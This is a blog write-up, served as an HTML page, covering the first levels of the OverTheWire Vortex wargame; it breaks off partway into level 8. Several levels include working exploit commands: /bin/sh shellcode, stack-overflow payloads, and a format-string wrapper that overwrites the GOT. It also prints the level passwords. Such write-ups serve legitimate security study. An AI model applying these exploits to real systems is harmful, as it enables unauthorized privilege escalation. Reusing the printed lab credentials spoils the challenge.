@@ -1,0 +1,1274 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge,chrome=1">
+  <title>Overthewire Vortex Wargame - L3o</title>
+  <meta name="renderer" content="webkit" />
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1"/>
+
+<meta http-equiv="Cache-Control" content="no-transform" />
+<meta http-equiv="Cache-Control" content="no-siteapp" />
+
+<meta name="theme-color" content="#f8f5ec" />
+<meta name="msapplication-navbutton-color" content="#f8f5ec">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="#f8f5ec">
+
+
+<meta name="author" content="L3o" /><meta name="description" content="Description:
+The Vortex wargame is currently composed of 27 levels. Most files you need are in /vortex/.
+" /><meta name="keywords" content="Hugo, theme, even" />
+
+
+
+
+
+
+<meta name="generator" content="Hugo 0.79.1 with theme even" />
+
+
+<link rel="canonical" href="https://l3ouu4n9.github.io/post/wargames/overthewire/2019-12-02-overthewire-vortex/" />
+<link rel="apple-touch-icon" sizes="180x180" href="/apple-touch-icon.png">
+<link rel="icon" type="image/png" sizes="32x32" href="/favicon-32x32.png">
+<link rel="icon" type="image/png" sizes="16x16" href="/favicon-16x16.png">
+<link rel="manifest" href="/manifest.json">
+<link rel="mask-icon" href="/safari-pinned-tab.svg" color="#5bbad5">
+
+
+
+<link href="/sass/main.min.8740bc2b6e4004cab7f469b60373cb7a6db8d04ba7a66fdb32f367583ab051b1.css" rel="stylesheet">
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fancyapps/fancybox@3.1.20/dist/jquery.fancybox.min.css" integrity="sha256-7TyXnr2YU040zfSP+rEcz29ggW4j56/ujTPwjMzyqFY=" crossorigin="anonymous">
+
+
+<meta property="og:title" content="Overthewire Vortex Wargame" />
+<meta property="og:description" content="Description:
+The Vortex wargame is currently composed of 27 levels. Most files you need are in /vortex/." />
+<meta property="og:type" content="article" />
+<meta property="og:url" content="https://l3ouu4n9.github.io/post/wargames/overthewire/2019-12-02-overthewire-vortex/" />
+<meta property="article:published_time" content="2019-12-02T00:00:00+08:00" />
+<meta property="article:modified_time" content="2019-12-02T00:00:00+08:00" />
+<meta itemprop="name" content="Overthewire Vortex Wargame">
+<meta itemprop="description" content="Description:
+The Vortex wargame is currently composed of 27 levels. Most files you need are in /vortex/.">
+<meta itemprop="datePublished" content="2019-12-02T00:00:00+08:00" />
+<meta itemprop="dateModified" content="2019-12-02T00:00:00+08:00" />
+<meta itemprop="wordCount" content="4381">
+
+
+
+<meta itemprop="keywords" content="overthewire,vortex," />
+<meta name="twitter:card" content="summary"/>
+<meta name="twitter:title" content="Overthewire Vortex Wargame"/>
+<meta name="twitter:description" content="Description:
+The Vortex wargame is currently composed of 27 levels. Most files you need are in /vortex/."/>
+
+<!--[if lte IE 9]>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/classlist/1.1.20170427/classList.min.js"></script>
+<![endif]-->
+
+<!--[if lt IE 9]>
+  <script src="https://cdn.jsdelivr.net/npm/html5shiv@3.7.3/dist/html5shiv.min.js"></script>
+  <script src="https://cdn.jsdelivr.net/npm/respond.js@1.4.2/dest/respond.min.js"></script>
+<![endif]-->
+
+</head>
+<body>
+  <div id="mobile-navbar" class="mobile-navbar">
+  <div class="mobile-header-logo">
+    <a href="/" class="logo">L3o</a>
+  </div>
+  <div class="mobile-navbar-icon">
+    <span></span>
+    <span></span>
+    <span></span>
+  </div>
+</div>
+<nav id="mobile-menu" class="mobile-menu slideout-menu">
+  <ul class="mobile-menu-list">
+    <a href="/">
+        <li class="mobile-menu-item">Home</li>
+      </a><a href="/post/">
+        <li class="mobile-menu-item">Archives</li>
+      </a><a href="/tags/">
+        <li class="mobile-menu-item">Tags</li>
+      </a><a href="/categories/">
+        <li class="mobile-menu-item">Categories</li>
+      </a><a href="/about/">
+        <li class="mobile-menu-item">About</li>
+      </a>
+  </ul>
+</nav>
+  <div class="container" id="mobile-panel">
+    <header id="header" class="header">
+        <div class="logo-wrapper">
+  <a href="/" class="logo">L3o</a>
+</div>
+
+<nav class="site-navbar">
+  <ul id="menu" class="menu">
+    <li class="menu-item">
+        <a class="menu-item-link" href="/">Home</a>
+      </li><li class="menu-item">
+        <a class="menu-item-link" href="/post/">Archives</a>
+      </li><li class="menu-item">
+        <a class="menu-item-link" href="/tags/">Tags</a>
+      </li><li class="menu-item">
+        <a class="menu-item-link" href="/categories/">Categories</a>
+      </li><li class="menu-item">
+        <a class="menu-item-link" href="/about/">About</a>
+      </li>
+  </ul>
+</nav>
+    </header>
+
+    <main id="main" class="main">
+      <div class="content-wrapper">
+        <div id="content" class="content">
+          <article class="post">
+    
+    <header class="post-header">
+      <h1 class="post-title">Overthewire Vortex Wargame</h1>
+
+      <div class="post-meta">
+        <span class="post-time"> 2019-12-02 </span>
+        <div class="post-category">
+            <a href="/categories/wargame/"> wargame </a>
+            </div>
+          <span class="more-meta"> 4381 words </span>
+          <span class="more-meta"> 21 mins read </span>
+        
+      </div>
+    </header>
+
+    <div class="post-toc" id="post-toc">
+  <h2 class="post-toc-title">Contents</h2>
+  <div class="post-toc-content">
+    <nav id="TableOfContents">
+  <ul>
+    <li><a href="#level-0---level-1">Level 0 -&gt; Level 1</a></li>
+    <li><a href="#level-1---level-2">Level 1 -&gt; Level 2</a></li>
+    <li><a href="#level-2---level-3">Level 2 -&gt; Level 3</a></li>
+    <li><a href="#level-3---level-4">Level 3 -&gt; Level 4</a></li>
+    <li><a href="#level-4---level-5">Level 4 -&gt; Level 5</a></li>
+    <li><a href="#level-5---level-6">Level 5 -&gt; Level 6</a></li>
+    <li><a href="#level-6---level-7">Level 6 -&gt; Level 7</a></li>
+    <li><a href="#level-7---level-8">Level 7 -&gt; Level 8</a></li>
+    <li><a href="#level-8---level-9">Level 8 -&gt; Level 9</a></li>
+    <li><a href="#level-9---level-10">Level 9 -&gt; Level 10</a></li>
+    <li><a href="#level-10---level-11">Level 10 -&gt; Level 11</a></li>
+    <li><a href="#level-11---level-12">Level 11 -&gt; Level 12</a></li>
+    <li><a href="#level-12---level-13">Level 12 -&gt; Level 13</a></li>
+    <li><a href="#level-13---level-14">Level 13 -&gt; Level 14</a></li>
+    <li><a href="#level-14---level-15">Level 14 -&gt; Level 15</a></li>
+    <li><a href="#level-15---level-16">Level 15 -&gt; Level 16</a></li>
+    <li><a href="#level-16---level-17">Level 16 -&gt; Level 17</a></li>
+  </ul>
+</nav>
+  </div>
+</div>
+    <div class="post-content">
+      <p>Description:<br>
+The Vortex wargame is currently composed of 27 levels. Most files you need are in /vortex/.</p>
+<h1 id="level-0---level-1">Level 0 -&gt; Level 1</h1>
+<blockquote>
+<p>Your goal is to connect to port 5842 on vortex.labs.overthewire.org and read in 4 unsigned integers in host byte order. Add these integers together and send back the results to get a username and password for vortex1. This information can be used to log in using SSH.<br>
+<br>
+Note: vortex is on an 32bit x86 machine (meaning, a little endian architecture)</p>
+</blockquote>
+<p>I write a script to handle this challenge.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-python" data-lang="python"><span class="kn">import</span> <span class="nn">socket</span>
+<span class="kn">import</span> <span class="nn">struct</span>
+
+<span class="n">HOST</span> <span class="o">=</span> <span class="s1">&#39;vortex.labs.overthewire.org&#39;</span>
+<span class="n">PORT</span> <span class="o">=</span> <span class="mi">5842</span>
+
+<span class="n">s</span> <span class="o">=</span> <span class="n">socket</span><span class="o">.</span><span class="n">socket</span><span class="p">(</span><span class="n">socket</span><span class="o">.</span><span class="n">AF_INET</span><span class="p">,</span> <span class="n">socket</span><span class="o">.</span><span class="n">SOCK_STREAM</span><span class="p">)</span>
+<span class="n">s</span><span class="o">.</span><span class="n">connect</span><span class="p">((</span><span class="n">HOST</span><span class="p">,</span> <span class="n">PORT</span><span class="p">))</span>
+<span class="n">data</span> <span class="o">=</span> <span class="n">s</span><span class="o">.</span><span class="n">recv</span><span class="p">(</span><span class="mi">16</span><span class="p">)</span>
+
+<span class="c1">#print(&#34; &#34;.join(c.encode(&#39;hex&#39;) for c in data))</span>
+
+<span class="n">nums</span> <span class="o">=</span> <span class="n">struct</span><span class="o">.</span><span class="n">unpack</span><span class="p">(</span><span class="s1">&#39;&lt;IIII&#39;</span><span class="p">,</span> <span class="n">data</span><span class="p">)</span>
+<span class="n">total_num</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="k">for</span> <span class="n">n</span> <span class="ow">in</span> <span class="n">nums</span><span class="p">:</span>
+	<span class="n">total_num</span> <span class="o">+=</span> <span class="n">n</span>
+<span class="n">total_num</span> <span class="o">=</span> <span class="n">total_num</span> <span class="o">%</span> <span class="p">(</span><span class="mi">256</span><span class="o">**</span><span class="mi">4</span><span class="p">)</span>
+<span class="k">print</span><span class="p">(</span><span class="n">total_num</span><span class="p">)</span>
+<span class="n">ans</span> <span class="o">=</span> <span class="n">struct</span><span class="o">.</span><span class="n">pack</span><span class="p">(</span><span class="s1">&#39;&lt;I&#39;</span><span class="p">,</span> <span class="n">total_num</span><span class="p">)</span>
+
+<span class="n">s</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">ans</span><span class="p">)</span>
+<span class="n">data</span> <span class="o">=</span> <span class="n">s</span><span class="o">.</span><span class="n">recv</span><span class="p">(</span><span class="mi">128</span><span class="p">)</span>
+<span class="k">print</span><span class="p">(</span><span class="nb">repr</span><span class="p">(</span><span class="n">data</span><span class="p">))</span>
+<span class="n">s</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+</code></pre></td></tr></table>
+</div>
+</div><p>First, it makes a connection and get 16 bytes for 4 unsigned integers. Later, it uses <code>unpack</code> to get those 4 numbers and add them together. We need to send back an unsigned integer, but the sum may overflow. To solve this problem, we need to let the sum mod 256^4.</p>
+<p>After we pack and send it back, we can get the information <code>'Username: vortex1 Password: Gq#qu3bF3'</code>.</p>
+<br>
+<h1 id="level-1---level-2">Level 1 -&gt; Level 2</h1>
+<blockquote>
+<p>We are looking for a specific value in ptr. You may need to consider how bash handles EOF.</p>
+</blockquote>
+<p><img src="/overthewire/vortex/lv1.png" alt="Local Picture" title="Local Picture"></p>
+<p>If we can make <code>ptr</code> = <code>0xca ...</code>, we can get the shell. Now the value of <code>ptr</code> is at <code>buf + (sizeof(buf)/2)</code>, so need to minus (256+5) to get to <code>esp+0x17</code>, and if we give it <code>\xca</code> and any value to trigger default, we can get the shell.</p>
+<p>By executing <code>(python -c 'print(&quot;\\&quot;*261+&quot;\xca&quot;+&quot;A&quot;)') | /vortex/vortex1</code>, we can get the shell and the flag <code>23anbT\rE</code>.</p>
+<br>
+<h1 id="level-2---level-3">Level 2 -&gt; Level 3</h1>
+<blockquote>
+<p>Create a special tar file</p>
+</blockquote>
+<p><img src="/overthewire/vortex/lv2.png" alt="Local Picture" title="Local Picture"></p>
+<p>It is a very simple tar function. But we need to be careful that it does not use option <code>-P</code>, so we cannot use absolute names in files.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-bash" data-lang="bash"><span class="nb">cd</span> /etc/vortex_pass
+/vortex/vortex2 vortex3
+<span class="nb">cd</span> /tmp/l3o
+tar xvf /tmp/ownership.<span class="se">\$\$</span>.tar
+cat vortex3
+</code></pre></td></tr></table>
+</div>
+</div><p>And we can get the flag <code>64ncXTvx#</code>.</p>
+<br>
+<h1 id="level-3---level-4">Level 3 -&gt; Level 4</h1>
+<blockquote>
+<p>This level is pretty straight forward. Just sit down and understand what the code is doing. Your shellcode will require a setuid(LEVEL4_UID) since bash drops effective privileges. You could alternatively write a quick setuid(geteuid()) wrapper around bash.<br>
+<br>
+NOTE: ctors/dtors might no longer be writable, although this level is compiled with -Wl,-z,norelro. Lookup some information about this</p>
+</blockquote>
+<p><img src="/overthewire/vortex/lv3_1.png" alt="Local Picture" title="Local Picture"></p>
+<p>If we look at the code, we can see that with 132 bytes paddings we can overwrite the value in <code>lpp</code>. Later, the address of <code>buf</code> will be stored in the space, which is content of <code>lpp</code> as address, and the space of that address&rsquo;s content as address, and it will call <code>exit(0)</code>.</p>
+<p><img src="/overthewire/vortex/lv3_2.png" alt="Local Picture" title="Local Picture"></p>
+<p>Take a look at <code>exit</code>, it will jump to <code>0x8049734</code>, if we can make its content to the address of our shellcode, we can get the shell and the flag.</p>
+<p>We can execute <code>/vortex/vortex3 $(python -c 'print(&quot;\x90&quot;*100+&quot;\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62 \x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80\x31\xc0\x40\xcd \x80&quot;+&quot;A&quot;*4+&quot;\x12\x83\x04\x08&quot;)')</code>. <code>0x8048312</code> will be stored in <code>lpp</code>, and the address <code>0x8048312</code> have the content <code>0x8049734</code>, and the content in address <code>0x8049734</code> will be replaced by the address of <code>buf</code>.</p>
+<p>And we can get the shell and the flag <code>2YmgK1=jw</code>.</p>
+<br>
+<h1 id="level-4---level-5">Level 4 -&gt; Level 5</h1>
+<blockquote>
+<p>This is the common format string bug, exploit it with care though as a check is made with argc. What is the layout of a process’s memory? How are programs executed?</p>
+</blockquote>
+<p>In this challenge, we can use format string vulnerability to modify GOT.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span><span class="lnt">7
+</span><span class="lnt">8
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-c" data-lang="c"><span class="cp">#include</span> <span class="cpf">&lt;stdlib.h&gt;</span><span class="cp">
+</span><span class="cp"></span>
+<span class="kt">int</span> <span class="nf">main</span><span class="p">(</span><span class="kt">int</span> <span class="n">argc</span><span class="p">,</span> <span class="kt">char</span> <span class="o">**</span><span class="n">argv</span><span class="p">)</span>
+<span class="p">{</span>
+        <span class="k">if</span><span class="p">(</span><span class="n">argc</span><span class="p">)</span> <span class="n">exit</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+        <span class="n">printf</span><span class="p">(</span><span class="n">argv</span><span class="p">[</span><span class="mi">3</span><span class="p">]);</span>
+        <span class="n">exit</span><span class="p">(</span><span class="n">EXIT_FAILURE</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></td></tr></table>
+</div>
+</div><p>Since argc needs to be 0, we need to use a C program as wrapper. <code>exit</code> is going to jump to the content in the address <code>0x0804a014</code>. We need to modify its content.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-c" data-lang="c"><span class="cp">#include</span><span class="cpf">&lt;unistd.h&gt;</span><span class="cp">
+</span><span class="cp"></span><span class="kt">int</span> <span class="nf">main</span><span class="p">(){</span>
+    <span class="kt">char</span><span class="o">*</span> <span class="n">path</span><span class="o">=</span><span class="s">&#34;/vortex/vortex4&#34;</span><span class="p">;</span>
+    <span class="kt">char</span><span class="o">*</span> <span class="n">argv</span><span class="p">[]</span><span class="o">=</span><span class="p">{</span>
+        <span class="nb">NULL</span>
+    <span class="p">};</span>
+    <span class="kt">char</span><span class="o">*</span> <span class="n">envp</span><span class="p">[]</span><span class="o">=</span><span class="p">{</span>
+        <span class="s">&#34;</span><span class="se">\x14\xa0\x04\x08\x16\xa0\x04\x08\x90\x90\x90</span><span class="s">&#34;</span><span class="p">,</span>
+        <span class="s">&#34;</span><span class="se">\x90\x90\x90\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80\x31\xc0\x40\xcd\x80</span><span class="s">&#34;</span><span class="p">,</span>
+        <span class="s">&#34;%57244x%100$hn%8291x%101$hn&#34;</span>
+    <span class="p">};</span>
+    <span class="n">execve</span><span class="p">(</span><span class="n">path</span><span class="p">,</span> <span class="n">argv</span><span class="p">,</span> <span class="n">envp</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></td></tr></table>
+</div>
+</div><p>Envp[0] contains the address we are going to modify, once two bytes, and it is at <code>0xffffdf90</code>. When <code>printf</code> is executed, esp is at <code>0xffffde00</code>, so the offset is 100 and 101. Envp[1] contains the shellcode. Envp[2] is going to be printed out by <code>printf</code>, and its the payload of our format string vulnerability. Our shellcode is at <code>0xffffdf9c</code>, 57244 = 0xdf9c, 8291 = 0xffff-0xdf9c. At the end, we can have <code>0xffffdf9c</code> in the address <code>0x0804a014</code>.</p>
+<p>And we can get the shell and the flag <code>:4VtbC4lr</code>.</p>
+<br>
+<h1 id="level-5---level-6">Level 5 -&gt; Level 6</h1>
+<blockquote>
+<p>A password is required for the next level. vortex5.c and md5.h. a-z,A-Z,0-9 is the search space. The password length is 5 chars long, it was originally 7 chars long.</p>
+</blockquote>
+<p>This challenge is very simple, we only need to look at the main function.</p>
+<p><img src="/overthewire/vortex/lv5.png" alt="Local Picture" title="Local Picture"></p>
+<p>It compares the result with md5 <code>155fb95d04287b757c996d77b5ea51f7</code>. We can go to some md5 cracking website and find the result <code>rlTf6</code> immediately.</p>
+<p>And we can get the shell and the flag <code>*uy5qDRb2</code>.</p>
+<br>
+<h1 id="level-6---level-7">Level 6 -&gt; Level 7</h1>
+<blockquote>
+<p>You must disassemble this level’s exploitable application in order to find the hole.</p>
+</blockquote>
+<p>We can see that <code>vortex6</code> keep exeucting <code>execve(&quot;/vortex/vortex6&quot;, &quot;/vortex/vortex6&quot;, 0)</code>. We use the following code to make a test.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-c" data-lang="c"><span class="cp">#include</span><span class="cpf">&lt;unistd.h&gt;</span><span class="cp">
+</span><span class="cp"></span>
+<span class="kt">int</span> <span class="nf">main</span><span class="p">(){</span>
+    <span class="kt">char</span><span class="o">*</span> <span class="n">argv</span><span class="p">[]</span><span class="o">=</span><span class="p">{</span>
+        <span class="s">&#34;AAAA&#34;</span><span class="p">,</span>
+        <span class="s">&#34;BBBB&#34;</span><span class="p">,</span>
+        <span class="s">&#34;CCCC&#34;</span>
+    <span class="p">};</span>
+    <span class="kt">char</span><span class="o">*</span> <span class="n">envp</span><span class="p">[]</span><span class="o">=</span><span class="p">{</span>
+        <span class="s">&#34;DDDD&#34;</span><span class="p">,</span>
+        <span class="s">&#34;EEEE&#34;</span><span class="p">,</span>
+        <span class="s">&#34;FFFF&#34;</span>
+    <span class="p">};</span>
+    <span class="n">execve</span><span class="p">(</span><span class="s">&#34;/vortex/vortex6&#34;</span><span class="p">,</span> <span class="n">argv</span><span class="p">,</span> <span class="n">envp</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></td></tr></table>
+</div>
+</div><p>First, we find that it will compare <code>DDDD</code> with <code>0</code>. If they are the same, it will execute <code>printf</code> and <code>exit</code>. If they are not, it will execute <code>execve(&quot;AAAA&quot;, &quot;AAAA&quot;, 0)</code>.</p>
+<p>When we replace <code>AAAA</code> to <code>/bin/sh</code>, we can get the shell and the flag <code>Y52jxHtt/</code>.</p>
+<br>
+<h1 id="level-7---level-8">Level 7 -&gt; Level 8</h1>
+<blockquote>
+<p>This level requires CRC_32(argv[1], strlen(argv[1])) to be 0xe1ca95ee. You might need to extract the crc tables from the program.</p>
+</blockquote>
+<p><img src="/overthewire/vortex/lv7_1.png" alt="Local Picture" title="Local Picture"></p>
+<p>In this challenge, with buffer overflow, we can get the shell easily. However, we need to pass the check of <code>crc32</code>.</p>
+<p>From gdb, we know we need 74 bytes paddings and after we put the shellcode in the environment variable, its address is <code>0xffffdecc</code>. So we can execute <code>/vortex/vortex7 $(python -c 'print(&quot;A&quot;*74+&quot;\xcc\xde\xff\xff&quot;)')</code>, but we cannot not get the shell yet. We got <code>0x4759f8c9</code>, which is the crc32 value.</p>
+<p>To change <code>0x4759f8c9</code> to <code>0xe1ca95ee</code>, we can use the following trick.</p>
+<p><img src="/overthewire/vortex/lv7_2.png" alt="Local Picture" title="Local Picture"></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span><span class="lnt">38
+</span><span class="lnt">39
+</span><span class="lnt">40
+</span><span class="lnt">41
+</span><span class="lnt">42
+</span><span class="lnt">43
+</span><span class="lnt">44
+</span><span class="lnt">45
+</span><span class="lnt">46
+</span><span class="lnt">47
+</span><span class="lnt">48
+</span><span class="lnt">49
+</span><span class="lnt">50
+</span><span class="lnt">51
+</span><span class="lnt">52
+</span><span class="lnt">53
+</span><span class="lnt">54
+</span><span class="lnt">55
+</span><span class="lnt">56
+</span><span class="lnt">57
+</span><span class="lnt">58
+</span><span class="lnt">59
+</span><span class="lnt">60
+</span><span class="lnt">61
+</span><span class="lnt">62
+</span><span class="lnt">63
+</span><span class="lnt">64
+</span><span class="lnt">65
+</span><span class="lnt">66
+</span><span class="lnt">67
+</span><span class="lnt">68
+</span><span class="lnt">69
+</span><span class="lnt">70
+</span><span class="lnt">71
+</span><span class="lnt">72
+</span><span class="lnt">73
+</span><span class="lnt">74
+</span><span class="lnt">75
+</span><span class="lnt">76
+</span><span class="lnt">77
+</span><span class="lnt">78
+</span><span class="lnt">79
+</span><span class="lnt">80
+</span><span class="lnt">81
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-fallback" data-lang="fallback">CRC-32 Table
+
+  00h   00000000 77073096 EE0E612C 990951BA
+  04h   076DC419 706AF48F E963A535 9E6495A3
+  08h   0EDB8832 79DCB8A4 E0D5E91E 97D2D988
+  0Ch   09B64C2B 7EB17CBD E7B82D07 90BF1D91
+
+  10h   1DB71064 6AB020F2 F3B97148 84BE41DE
+  14h   1ADAD47D 6DDDE4EB F4D4B551 83D385C7
+  18h   136C9856 646BA8C0 FD62F97A 8A65C9EC
+  1Ch   14015C4F 63066CD9 FA0F3D63 8D080DF5
+
+  20h   3B6E20C8 4C69105E D56041E4 A2677172
+  24h   3C03E4D1 4B04D447 D20D85FD A50AB56B
+  28h   35B5A8FA 42B2986C DBBBC9D6 ACBCF940
+  2Ch   32D86CE3 45DF5C75 DCD60DCF ABD13D59
+
+  30h   26D930AC 51DE003A C8D75180 BFD06116
+  34h   21B4F4B5 56B3C423 CFBA9599 B8BDA50F
+  38h   2802B89E 5F058808 C60CD9B2 B10BE924
+  3Ch   2F6F7C87 58684C11 C1611DAB B6662D3D
+
+  40h   76DC4190 01DB7106 98D220BC EFD5102A
+  44h   71B18589 06B6B51F 9FBFE4A5 E8B8D433
+  48h   7807C9A2 0F00F934 9609A88E E10E9818
+  4Ch   7F6A0DBB 086D3D2D 91646C97 E6635C01
+
+  50h   6B6B51F4 1C6C6162 856530D8 F262004E
+  54h   6C0695ED 1B01A57B 8208F4C1 F50FC457
+  58h   65B0D9C6 12B7E950 8BBEB8EA FCB9887C
+  5Ch   62DD1DDF 15DA2D49 8CD37CF3 FBD44C65
+
+  60h   4DB26158 3AB551CE A3BC0074 D4BB30E2
+  64h   4ADFA541 3DD895D7 A4D1C46D D3D6F4FB
+  68h   4369E96A 346ED9FC AD678846 DA60B8D0
+  6Ch   44042D73 33031DE5 AA0A4C5F DD0D7CC9
+
+  70h   5005713C 270241AA BE0B1010 C90C2086
+  74h   5768B525 206F85B3 B966D409 CE61E49F
+  78h   5EDEF90E 29D9C998 B0D09822 C7D7A8B4
+  7Ch   59B33D17 2EB40D81 B7BD5C3B C0BA6CAD
+
+  80h   EDB88320 9ABFB3B6 03B6E20C 74B1D29A
+  84h   EAD54739 9DD277AF 04DB2615 73DC1683
+  88h   E3630B12 94643B84 0D6D6A3E 7A6A5AA8
+  8Ch   E40ECF0B 9309FF9D 0A00AE27 7D079EB1
+
+  90h   F00F9344 8708A3D2 1E01F268 6906C2FE
+  94h   F762575D 806567CB 196C3671 6E6B06E7
+  98h   FED41B76 89D32BE0 10DA7A5A 67DD4ACC
+  9Ch   F9B9DF6F 8EBEEFF9 17B7BE43 60B08ED5
+
+  A0h   D6D6A3E8 A1D1937E 38D8C2C4 4FDFF252
+  A4h   D1BB67F1 A6BC5767 3FB506DD 48B2364B
+  A8h   D80D2BDA AF0A1B4C 36034AF6 41047A60
+  ACh   DF60EFC3 A867DF55 316E8EEF 4669BE79
+
+  B0h   CB61B38C BC66831A 256FD2A0 5268E236
+  B4h   CC0C7795 BB0B4703 220216B9 5505262F
+  B8h   C5BA3BBE B2BD0B28 2BB45A92 5CB36A04
+  BCh   C2D7FFA7 B5D0CF31 2CD99E8B 5BDEAE1D
+
+  C0h   9B64C2B0 EC63F226 756AA39C 026D930A
+  C4h   9C0906A9 EB0E363F 72076785 05005713
+  C8h   95BF4A82 E2B87A14 7BB12BAE 0CB61B38
+  CCh   92D28E9B E5D5BE0D 7CDCEFB7 0BDBDF21
+
+  D0h   86D3D2D4 F1D4E242 68DDB3F8 1FDA836E
+  D4h   81BE16CD F6B9265B 6FB077E1 18B74777
+  D8h   88085AE6 FF0F6A70 66063BCA 11010B5C
+  DCh   8F659EFF F862AE69 616BFFD3 166CCF45
+
+  E0h   A00AE278 D70DD2EE 4E048354 3903B3C2
+  E4h   A7672661 D06016F7 4969474D 3E6E77DB
+  E8h   AED16A4A D9D65ADC 40DF0B66 37D83BF0
+  ECh   A9BCAE53 DEBB9EC5 47B2CF7F 30B5FFE9
+
+  F0h   BDBDF21C CABAC28A 53B39330 24B4A3A6
+  F4h   BAD03605 CDD70693 54DE5729 23D967BF
+  F8h   B3667A2E C4614AB8 5D681B02 2A6F2B94
+  FCh   B40BBE37 C30C8EA1 5A05DF1B 2D02EF8D
+</code></pre></td></tr></table>
+</div>
+</div><p>After using this technique, we can get the appending value <code>0x3da97bf1</code>.</p>
+<p>By executing <code>/vortex/vortex7 $(python -c 'print(&quot;A&quot;*74+&quot;\xcc\xde\xff\xff&quot;+&quot;\x3d\xa9\x7b\xf1&quot;)')</code>, we can get the shell and the flag <code>X70A_gcgl</code>.</p>
+<br>
+<h1 id="level-8---level-9">Level 8 -&gt; Level 9</h1>
+<blockquote>
+<p>Disassemble this dynamically linked executable.</p>
+</blockquote>
+<p>If we decompile the program, we can get pseudocode as follows.</p>
+<p><img src="/overthewire/vortex/lv8_1.png" alt="Local Picture" title="Local Picture"></p>
+<p><img src="/overthewire/vortex/lv8_2.png" alt="Local Picture" title="Local Picture"></p>
+<p><img src="/overthewire/vortex/lv8_3.png" alt="Local Picture" title="Local Picture"></p>
+<p>It creates a thread to execute <code>safecode</code>, drop the privilege, and executes <code>unsafecode</code>. We can do buffer overflow in unsafecode easily, but since it does not have priviledge, getting the shell is not an option.</p>
